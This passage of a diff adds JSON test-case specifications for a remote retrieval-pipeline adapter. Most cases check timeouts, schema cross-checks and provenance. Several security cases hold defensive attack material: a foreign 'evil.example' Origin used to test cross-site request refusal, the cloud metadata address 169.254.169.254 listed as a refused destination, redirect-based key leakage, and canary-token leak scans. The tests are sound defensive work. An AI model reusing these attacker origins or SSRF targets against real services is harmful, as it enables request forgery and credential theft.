+        "Fake sends 1 MiB with Content-Length: 100",
+        "Fake sends exactly 65 536 bytes of valid JSON"
+      ],
+      "expected": [
+        "The first three fail with RETRIEVAL_FAILED naming the cap; the adapter stops reading within one chunk of the cap",
+        "The exact-size response is accepted"
+      ]
+    },
+    {
+      "id": "TC-RMT-025",
+      "title": "Timeouts and client aborts cancel the remote request",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "negative",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.05",
+        "taskIds": [
+          "TK-13.05.02"
+        ]
+      },
+      "steps": [
+        "timeoutMs 200; fake delays the response 2 s",
+        "Start POST /query/stream and disconnect the client while the fake is delaying"
+      ],
+      "expected": [
+        "504 UPSTREAM_TIMEOUT naming timeoutMs; no retry is made",
+        "The fake sees its request aborted; no error event is written; no further request is made"
+      ]
+    },
+    {
+      "id": "TC-RMT-026",
+      "title": "Plain http off loopback is refused unless allowed, and then warned about",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.05",
+        "taskIds": [
+          "TK-13.05.03"
+        ]
+      },
+      "steps": [
+        "Build the adapter with an http URL on a non-loopback name whose host is not in insecureHttpHosts (injected fetch)",
+        "Add the host to insecureHttpHosts; run two queries"
+      ],
+      "expected": [
+        "connect() fails before any request",
+        "Both runs succeed and each payload's warnings include the insecure-transport warning"
+      ]
+    },
+    {
+      "id": "TC-RMT-027",
+      "title": "TLS verification failures are reported and cannot be bypassed",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.05",
+        "taskIds": [
+          "TK-13.05.03",
+          "TK-13.05.06"
+        ]
+      },
+      "steps": [
+        "Serve the fake over HTTPS on loopback with a self-signed certificate; connect",
+        "Search the options schema and adapter dependencies for any verification switch",
+        "Start the test process with NODE_EXTRA_CA_CERTS naming the test CA and connect"
+      ],
+      "expected": [
+        "ADAPTER_CONNECT_FAILED 'TLS verification failed' with the tailscale cert hint; no fallback to http is attempted",
+        "No option disables verification; unknown option keys such as rejectUnauthorized are rejected at startup",
+        "Connect succeeds with the CA trusted"
+      ]
+    },
+    {
+      "id": "TC-RMT-028",
+      "title": "Non-JSON responses are rejected",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "negative",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.05",
+        "taskIds": [
+          "TK-13.05.02"
+        ]
+      },
+      "steps": [
+        "Fake answers 200 text/html with a login page",
+        "Fake answers 200 application/json with truncated JSON"
+      ],
+      "expected": [
+        "RETRIEVAL_FAILED saying the response is not JSON, with no body content beyond 200 scrubbed characters",
+        "RETRIEVAL_FAILED saying the response is not valid JSON"
+      ]
+    },
+    {
+      "id": "TC-RMT-029",
+      "title": "classifyEndpoint classifies addresses without resolving names",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.05",
+        "taskIds": [
+          "TK-13.05.04",
+          "TK-13.05.06"
+        ]
+      },
+      "steps": [
+        "Classify 127.0.0.1, ::1 and localhost",
+        "Classify 10.x, 172.16.x, 192.168.x, 100.64.x and fd00::",
+        "Classify 8.8.8.8, example.com and envy.example-tailnet.ts.net",
+        "Classify envy.example-tailnet.ts.net with that name in privateHosts",
+        "Classify 169.254.169.254 and fe80::1"
+      ],
+      "expected": [
+        "loopback",
+        "private",
+        "public; no DNS lookup is made",
+        "private",
+        "Refused as destinations"
+      ]
+    },
+    {
+      "id": "TC-RMT-030",
+      "title": "Embedding HTTP calls obey the outbound request policy",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.05",
+        "taskIds": [
+          "TK-13.05.05",
+          "TK-13.05.06"
+        ]
+      },
+      "steps": [
+        "Point an OpenAI-compatible embedding provider at a loopback fake that redirects to a second listener",
+        "Set its base URL to plain http on a non-loopback host, with and without the host in insecureHttpHosts",
+        "Run the existing embedding provider tests"
+      ],
+      "expected": [
+        "The redirect is refused and the second listener receives no request and no key",
+        "Refused at start-up without the setting; accepted with it and a warning on every run",
+        "Batching, retry and error mapping behave as before"
+      ]
+    },
+    {
+      "id": "TC-RMT-031",
+      "title": "connect() checks health and derives capabilities",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.06",
+        "taskIds": [
+          "TK-13.06.01",
+          "TK-13.06.03",
+          "TK-13.06.06"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-RECORDED"
+      ],
+      "appliesTo": [
+        "RemotePipelineAdapter"
+      ],
+      "steps": [
+        "Connect to the fake with profile jalingo-v1",
+        "Call connect() again",
+        "Connect with profile 'unknown'"
+      ],
+      "expected": [
+        "Capabilities: nativeMetric rank_fusion, queryEmbedding remote, selection budget, budget default 600, stages keyword (bm25, lower is better, limit 20) and vector (cosine_similarity, higher, limit 20)",
+        "Second connect makes one more health request and leaves state consistent",
+        "Unknown profile fails with ADAPTER_CONNECT_FAILED listing jalingo-v1"
+      ]
+    },
+    {
+      "id": "TC-RMT-032",
+      "title": "API version pin",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "negative",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.06",
+        "taskIds": [
+          "TK-13.06.03",
+          "TK-13.06.02"
+        ]
+      },
+      "appliesTo": [
+        "RemotePipelineAdapter"
+      ],
+      "steps": [
+        "Fake reports api_version 2.0 with pin 1",
+        "Fake reports 1.4 with extra unknown fields in health and search",
+        "Fake reports 1.1 at connect and 2.0 on a later search"
+      ],
+      "expected": [
+        "connect() fails naming both versions",
+        "Connect and search succeed; unknown fields are ignored",
+        "The search fails with RETRIEVAL_FAILED naming both versions"
+      ]
+    },
+    {
+      "id": "TC-RMT-033",
+      "title": "search() maps a recorded response to RetrievedChunk",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.06",
+        "taskIds": [
+          "TK-13.06.02",
+          "TK-13.06.04",
+          "TK-13.06.06"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-RECORDED"
+      ],
+      "appliesTo": [
+        "RemotePipelineAdapter"
+      ],
+      "steps": [
+        "Replay search-600.json through the adapter",
+        "Inspect the request the adapter sent"
+      ],
+      "expected": [
+        "One chunk per fused candidate; id, text, source (path) and metadata { path, headingPath, tags, hash, tokens } match the response",
+        "rawScore equals final; rawMetric is rank_fusion; rank follows final descending",
+        "Request body is exactly { query, budget, include_text: true } with Authorization: Bearer and Accept: application/json",
+        "reportPipeline received profile, apiVersion, indexVersion, stage counts, budget requested and used"
+      ]
+    },
+    {
+      "id": "TC-RMT-034",
+      "title": "Provenance is mapped for chunks in both lists, one list, boosted and unboosted",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.06",
+        "taskIds": [
+          "TK-13.06.04",
+          "TK-13.06.06"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "appliesTo": [
+        "RemotePipelineAdapter"
+      ],
+      "steps": [
+        "Search the calibration and wind-limit scenarios",
+        "Inspect provenance of a chunk in both lists, a keyword-only chunk, a vector-only chunk and a link-boosted chunk"
+      ],
+      "expected": [
+        "hits holds one entry per list the chunk was in, with that list's rank and raw score (BM25 negative, cosine as returned)",
+        "fusion.base is rrf, fusion.boosts is [{ name: link, value }], fusion.final equals rawScore, fusion.rank equals rank",
+        "Packed chunks have order, tokens and runningTotal; dropped chunks have tokens and a reason"
+      ]
+    },
+    {
+      "id": "TC-RMT-035",
+      "title": "Packed chunks are accepted; dropped chunks are rejected with a reason",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.06",
+        "taskIds": [
+          "TK-13.06.04",
+          "TK-13.06.06"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "appliesTo": [
+        "RemotePipelineAdapter"
+      ],
+      "steps": [
+        "Search the flat-field scenario at budget 600",
+        "Search the Hubble scenario (duplicate drop)",
+        "Fake returns a dropped reason 'stale_hash'",
+        "Fake omits one fused chunk from both packed and dropped",
+        "Search with includeRejected false"
+      ],
+      "expected": [
+        "rejected is false exactly for packed chunks; over-budget chunks have reason budget",
+        "The archived note has reason duplicate",
+        "Unknown reason maps to other, remoteReason keeps 'stale_hash', and a warning is raised",
+        "The omitted chunk is returned as dropped with reason other and a warning",
+        "Only packed chunks are returned"
+      ]
+    },
+    {
+      "id": "TC-RMT-036",
+      "title": "Response cross-checks: fail on what would make the payload wrong, warn on the rest",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "negative",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.06",
+        "taskIds": [
+          "TK-13.06.04",
+          "TK-13.06.02"
+        ]
+      },
+      "appliesTo": [
+        "RemotePipelineAdapter"
+      ],
+      "steps": [
+        "Fake omits chunks{} (text missing)",
+        "Fake repeats a chunk_id in fused[]",
+        "Fake lists a packed id that is not in fused[]",
+        "Fake echoes a different query",
+        "Fake returns fused[] unsorted",
+        "Fake returns final ≠ rrf + link_boost",
+        "Fake returns tokens_used different from the last running_total",
+        "Fake returns 201 fused candidates"
+      ],
+      "expected": [
+        "The first three and the last fail with RETRIEVAL_FAILED; the missing-text hint names include_text and chunks{}",
+        "Schema failures name at most three paths and no values",
+        "The other four succeed with one warning each; unsorted input is returned sorted"
+      ]
+    },
+    {
+      "id": "TC-RMT-037",
+      "title": "Transport and HTTP failures map to AdapterError codes with hints",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "negative",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.06",
+        "taskIds": [
+          "TK-13.06.05",
+          "TK-13.06.06"
+        ]
+      },
+      "appliesTo": [
+        "RemotePipelineAdapter"
+      ],
+      "steps": [
+        "Fake answers 401, 403, 404, 429 with Retry-After: 7, 500 with a 5 000-character body, 503",
+        "Injected fetch rejects with ECONNREFUSED, ENOTFOUND and a TLS error",
+        "Repeat each at connect() and at search()"
+      ],
+      "expected": [
+        "Codes match ARCHITECTURE §18.13 for connect and for search",
+        "401/403 hints name the token variable, not its value; network hints mention tailscale status; 429 is RATE_LIMITED with the delay",
+        "Body snippets are at most 200 characters",
+        "Every error is an AdapterError with adapterKind remote-pipeline; search is attempted once"
+      ]
+    },
+    {
+      "id": "TC-RMT-038",
+      "title": "An index version change between connect and search is reported",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.06",
+        "taskIds": [
+          "TK-13.06.04"
+        ]
+      },
+      "appliesTo": [
+        "RemotePipelineAdapter"
+      ],
+      "steps": [
+        "Connect with index_version A",
+        "Search; fake now reports index_version B",
+        "Search again"
+      ],
+      "expected": [
+        "First search warns that the index changed since connect and records B in pipeline.indexVersion",
+        "Second search does not repeat the warning"
+      ]
+    },
+    {
+      "id": "TC-RMT-039",
+      "title": "A query with no candidates returns an empty, well-formed result",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.06",
+        "taskIds": [
+          "TK-13.06.04",
+          "TK-13.06.06"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "appliesTo": [
+        "RemotePipelineAdapter"
+      ],
+      "steps": [
+        "Search a query for which the fake returns empty keyword, vector, fused, packed and dropped lists"
+      ],
+      "expected": [
+        "search() returns []",
+        "Pipeline info reports 0 candidates per stage, budget used 0, repack exact",
+        "No warning is raised"
+      ]
+    },
+    {
+      "id": "TC-RMT-040",
+      "title": "No embedding happens on the inspector's side for a remote run",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.07",
+        "taskIds": [
+          "TK-13.07.01",
+          "TK-13.07.06"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Build the runtime with an embedding configuration whose provider throws if embed() is called, and no embedding keys",
+        "Record all outbound fetches",
+        "POST /query for the remote adapter"
+      ],
+      "expected": [
+        "200 with chunks",
+        "embed() is never called; the embedding cache is not read or written",
+        "The only outbound origin is the remote pipeline's"
+      ]
+    },
+    {
+      "id": "TC-RMT-041",
+      "title": "POST /query and /query/stream return a version 2 payload with pipeline metadata",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.07",
+        "taskIds": [
+          "TK-13.07.02",
+          "TK-13.07.06"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "POST /query with budgetTokens 900",
+        "POST /query/stream with the same request",
+        "Validate both with InspectionPayloadSchema"
+      ],
+      "expected": [
+        "schemaVersion is 2; metadata.pipeline is present; metadata.adapterKind is remote-pipeline and nativeMetric rank_fusion",
+        "payload.request.budgetTokens is 900 and equals pipeline.budget.requested",
+        "The retrieval event carries pipeline; the assembled events equal the done payload",
+        "metadata.scoreHistogram counts the relative fused scores"
+      ]
+    },
+    {
+      "id": "TC-RMT-042",
+      "title": "By default nothing from a remote pipeline is sent to a public provider",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.07",
+        "taskIds": [
+          "TK-13.07.03",
+          "TK-13.07.06"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Configure the adapter without a generation option, with Claude as the generation provider; use a Claude transport that fails the test if called",
+        "POST /query",
+        "Set generation: skip and POST /query again"
+      ],
+      "expected": [
+        "200; prompt is built from the packed chunks",
+        "response.text is empty, response.skipped is { reason: provider_not_private }, attributionStatus is skipped, no response.error",
+        "With generation: skip the reason is adapter_retrieval_only",
+        "The Claude transport records zero requests, including count_tokens and attribution"
+      ]
+    },
+    {
+      "id": "TC-RMT-043",
+      "title": "generation: any sends the packed chunks in pack order, byte-identical to the displayed prompt",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.07",
+        "taskIds": [
+          "TK-13.07.02",
+          "TK-13.07.03"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS",
+        "TD-CLAUDE-FIXTURES"
+      ],
+      "steps": [
+        "Set generation: any; capture the request body sent to the Claude transport",
+        "POST /query with no chunkOrdering, then with chunkOrdering: reverse_score"
+      ],
+      "expected": [
+        "system and user sent equal prompt.systemPrompt and prompt.userMessage byte for byte",
+        "prompt.includedChunkIds are the packed chunks in pack order by default, and in reverse score order when asked",
+        "No dropped chunk's text is in the prompt"
+      ]
+    },
+    {
+      "id": "TC-RMT-044",
+      "title": "Info logs for a remote run hold counts, ids and codes only",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.07",
+        "taskIds": [
+          "TK-13.07.04"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Run a query at LOG_LEVEL=info",
+        "Run at LOG_LEVEL=debug without RPI_LOG_CONTENT",
+        "Run at debug with RPI_LOG_CONTENT=1"
+      ],
+      "expected": [
+        "retrieval stage_end has profile, apiVersion, indexVersion, keyword/vector/fused counts, packed, budget, tokensUsed",
+        "No path, heading path, tag, chunk text or query text in the first two runs",
+        "stage_content appears only in the third"
+      ]
+    },
+    {
+      "id": "TC-RMT-045",
+      "title": "Remote failures surface through the HTTP error envelope",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "negative",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.07",
+        "taskIds": [
+          "TK-13.07.06",
+          "TK-13.06.05"
+        ]
+      },
+      "steps": [
+        "Fake not listening; POST /query",
+        "Fake up at connect, then answering 500 on search",
+        "Fake slow beyond timeoutMs",
+        "Same three over POST /query/stream"
+      ],
+      "expected": [
+        "502 ADAPTER_CONNECT_FAILED with hint",
+        "502 RETRIEVAL_FAILED",
+        "504 UPSTREAM_TIMEOUT",
+        "Stream sends one error event with the same code and closes; /adapters shows the adapter in error with the message"
+      ]
+    },
+    {
+      "id": "TC-RMT-046",
+      "title": "The run id is sent as the trace header on the remote search call",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.07",
+        "taskIds": [
+          "TK-13.07.05",
+          "TK-13.07.06"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Set traceHeader: x-jalingo-trace-id on the adapter; POST /query",
+        "Remove traceHeader; POST /query",
+        "Set traceHeader: authorization"
+      ],
+      "expected": [
+        "The search request carries x-jalingo-trace-id equal to payload.id; the health request carries none",
+        "No trace header is sent",
+        "Start-up fails naming options.traceHeader"
+      ]
+    },
+    {
+      "id": "TC-RMT-047",
+      "title": "The fake remote pipeline is deterministic",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.08",
+        "taskIds": [
+          "TK-13.08.01",
+          "TK-13.08.02",
+          "TK-13.08.04"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Send the same search twice to the fetch handler and to the loopback listener",
+        "Send it with budgets 300, 600, 1200"
+      ],
+      "expected": [
+        "Response bodies are byte-identical between repeats and between the two forms",
+        "keyword, vector and fused lists are identical across budgets; only packed, dropped and tokens_used differ"
+      ]
+    },
+    {
+      "id": "TC-RMT-048",
+      "title": "Reference pipeline arithmetic matches hand-computed values",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.08",
+        "taskIds": [
+          "TK-13.08.01",
+          "TK-13.08.04"
+        ]
+      },
+      "steps": [
+        "Chunk at keyword rank 1 and vector rank 3",
+        "Chunk at keyword rank 20 only",
+        "Chunk with link boost 0.004",
+        "Pack chunks of 180, 150, 310, 140 tokens at budget 600 with greedy_skip and with greedy_stop"
+      ],
+      "expected": [
+        "rrf = 1/61 + 1/63 = 0.032266… (to 1e-12)",
+        "rrf = 1/80 = 0.0125",
+        "final = rrf + 0.004",
+        "greedy_skip packs 180, 150, 140 (470) and drops 310; greedy_stop packs 180, 150 (330) and drops the rest; running totals as computed"
+      ]
+    },
+    {
+      "id": "TC-RMT-049",
+      "title": "Recorded fixtures parse and re-pack exactly",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.08",
+        "taskIds": [
+          "TK-13.08.03",
+          "TK-13.08.04"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-RECORDED"
+      ],
+      "steps": [
+        "Parse health.json and every search-*.json with the jalingo-v1 schemas",
+        "Re-pack each search fixture at its own budget with packToBudget and the rule from health.json"
+      ],
+      "expected": [
+        "All parse with no unknown-reason or cross-check warnings",
+        "Packed ids, order and running totals equal the recorded ones at 300, 600 and 1200"
+      ]
+    },
+    {
+      "id": "TC-RMT-050",
+      "title": "The fake requires the bearer token and produces each scripted fault",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "negative",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.08",
+        "taskIds": [
+          "TK-13.08.02"
+        ]
+      },
+      "steps": [
+        "Call health and search with no token, a wrong token and the right token",
+        "Enable each fault in turn and call search"
+      ],
+      "expected": [
+        "401 JSON error envelope for the first two; 200 for the third",
+        "Each fault yields its documented status, headers and body (redirect Location, Retry-After, oversized length, delay, non-JSON, drifted schema, api_version 2.0, missing chunks{}, token echo)"
+      ]
+    },
+    {
+      "id": "TC-RMT-051",
+      "title": "Fixtures contain no token, no real host and no path outside the seeded vault",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "ci",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.08",
+        "taskIds": [
+          "TK-13.08.03",
+          "TK-13.08.05"
+        ]
+      },
+      "testData": [
+        "TD-CANARY",
+        "TD-REMOTE-RECORDED"
+      ],
+      "steps": [
+        "Run the fixture scan over fixtures/remote-pipeline/",
+        "Run the recording script against the fake with the canary as token and the fake set to echo it",
+        "Run it against a fake whose paths are not in the manifest"
+      ],
+      "expected": [
+        "No canary, no Bearer value, no .ts.net name other than the example",
+        "The script refuses to write and exits non-zero in both cases"
+      ]
+    },
+    {
+      "id": "TC-RMT-052",
+      "title": "Test mode starts with the fake remote pipeline attached",
+      "suiteId": "TS-REMOTE",
+      "level": "e2e",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "playwright",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.08",
+        "taskIds": [
+          "TK-13.08.05",
+          "TK-13.08.02"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Start the built app in test mode through Playwright's global setup",
+        "Open the adapter selector",
+        "Run the duty-astronomer query on the remote adapter"
+      ],
+      "expected": [
+        "The remote adapter is listed and connects",
+        "Panel 1 shows six packed chunks; no request leaves loopback"
+      ]
+    },
+    {
+      "id": "TC-RMT-053",
+      "title": "Contract: invariants 1, 2, 5 and 6 hold unchanged for the remote pipeline adapter",
+      "suiteId": "TS-REMOTE",
+      "level": "contract",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.09",
+        "taskIds": [
+          "TK-13.09.01",
+          "TK-13.09.03"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "appliesTo": [
+        "RemotePipelineAdapter"
+      ],
+      "steps": [
+        "Run TC-ADP-001, TC-ADP-002 and TC-ADP-004 from describeAdapterContract against RemotePipelineAdapter backed by the fake"
+      ],
+      "expected": [
+        "Scores non-increasing and rank === index + 1",
+        "Every score finite and in [0, 1]; rawScore finite; rawMetric equals nativeMetric (rank_fusion)",
+        "includeRejected false returns no rejected chunk; ids unique"
+      ]
+    },
+    {
+      "id": "TC-RMT-054",
+      "title": "Contract 3′: rejected iff dropped by the packer, independent of the threshold",
+      "suiteId": "TS-REMOTE",
+      "level": "contract",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.09",
+        "taskIds": [
+          "TK-13.09.02"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "appliesTo": [
+        "RemotePipelineAdapter"
+      ],
+      "steps": [
+        "search(q, { topK: 5, threshold: 0, includeRejected: true, budgetTokens: 600 })",
+        "Same with threshold 1",
+        "Same with topK 1"
+      ],
+      "expected": [
+        "rejected === (provenance.pack.decision === 'dropped') for every chunk",
+        "The three results are deeply equal: threshold and topK are not consulted",
+        "At least one accepted chunk has a lower score than some rejected chunk in the duplicate scenario, and the suite accepts that"
+      ]
+    },
+    {
+      "id": "TC-RMT-055",
+      "title": "Contract 4′ and 8: accepted tokens within the budget; provenance is consistent",
+      "suiteId": "TS-REMOTE",
+      "level": "contract",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.09",
+        "taskIds": [
+          "TK-13.09.02"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "appliesTo": [
+        "RemotePipelineAdapter"
+      ],
+      "steps": [
+        "Search at budgets 300, 600 and 1200",
+        "Search at a budget exactly equal to the running total after the third chunk"
+      ],
+      "expected": [
+        "Σ pack.tokens of accepted chunks ≤ budget and equals pipeline.budget.used",
+        "Exact fit packs the third chunk",
+        "Every chunk has provenance; fusion.final === rawScore; fusion.rank === rank; packed order is 1..m and runningTotal is non-decreasing"
+      ]
+    },
+    {
+      "id": "TC-RMT-056",
+      "title": "Contract 7: only AdapterError escapes the adapter",
+      "suiteId": "TS-REMOTE",
+      "level": "contract",
+      "type": "negative",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.09",
+        "taskIds": [
+          "TK-13.09.02",
+          "TK-13.09.03"
+        ]
+      },
+      "appliesTo": [
+        "RemotePipelineAdapter"
+      ],
+      "steps": [
+        "Trigger a network failure, an abort, a schema mismatch and a size-cap abort during search",
+        "Call search() before connect()"
+      ],
+      "expected": [
+        "Each rejection is an AdapterError with a code from ERROR_CODES and adapterKind remote-pipeline",
+        "No TypeError, AbortError, DOMException or ZodError is thrown to the caller"
+      ]
+    },
+    {
+      "id": "TC-RMT-057",
+      "title": "The parameterised suite leaves existing adapters' results unchanged",
+      "suiteId": "TS-REMOTE",
+      "level": "contract",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.09",
+        "taskIds": [
+          "TK-13.09.01",
+          "TK-13.09.03"
+        ]
+      },
+      "testData": [
+        "TD-METRIC-SET"
+      ],
+      "appliesTo": [
+        "InMemoryAdapter",
+        "ChromaAdapter",
+        "SupabaseAdapter",
+        "FileDirectoryAdapter"
+      ],
+      "steps": [
+        "Run the full suite for the four existing adapters before and after the parameterisation",
+        "Compare the result sets for the suite's queries"
+      ],
+      "expected": [
+        "TC-ADP-001 to TC-ADP-004 all run and pass for each",
+        "Result sets are deeply equal before and after"
+      ]
+    },
+    {
+      "id": "TC-RMT-058",
+      "title": "POST without application/json is refused before the pipeline runs",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.10",
+        "taskIds": [
+          "TK-13.10.01",
+          "TK-13.10.02"
+        ]
+      },
+      "steps": [
+        "POST /query with Content-Type: text/plain and a valid JSON body",
+        "POST /query as application/x-www-form-urlencoded",
+        "POST /query with no Content-Type",
+        "Repeat for /query/stream, /tokens/count and /adapters/:id/connect with a body"
+      ],
+      "expected": [
+        "415 with the error envelope for each",
+        "The adapter spy records no connect() or search() call"
+      ]
+    },
+    {
+      "id": "TC-RMT-059",
+      "title": "A foreign Origin is refused; the UI and command-line clients are not",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.10",
+        "taskIds": [
+          "TK-13.10.01",
+          "TK-13.10.02"
+        ]
+      },
+      "steps": [
+        "POST /query as application/json with Origin: https://evil.example",
+        "Same with Origin: http://localhost:5173",
+        "Same with the server's own origin",
+        "Same with no Origin header",
+        "GET /adapters with Origin: https://evil.example"
+      ],
+      "expected": [
+        "403 before any route runs; no adapter call",
+        "The three legitimate requests succeed",
+        "The foreign GET is refused as well, with no CORS headers"
+      ]
+    },
+    {
+      "id": "TC-RMT-060",
+      "title": "The guide's configuration example is valid and the documents agree with the code",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "ci",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.11",
+        "taskIds": [
+          "TK-13.11.01",
+          "TK-13.11.02"
+        ]
+      },
+      "steps": [
+        "Extract the JSON example from docs/adapters/remote-pipeline.md and ARCHITECTURE §18.2 and load each with ConfigSchema",
+        "Check every option in the guide's table exists in the options schema with the stated default, and the reverse",
+        "Check relative links in the guide, configuration.md and troubleshooting.md",
+        "Check the error messages quoted in the guide exist in the source"
+      ],
+      "expected": [
+        "Both examples load",
+        "Tables and schema agree",
+        "No broken link",
+        "Every quoted message is found"
+      ]
+    },
+    {
+      "id": "TC-RMT-061",
+      "title": "Live: attach to a JALINGO instance over the tailnet",
+      "suiteId": "TS-LIVE",
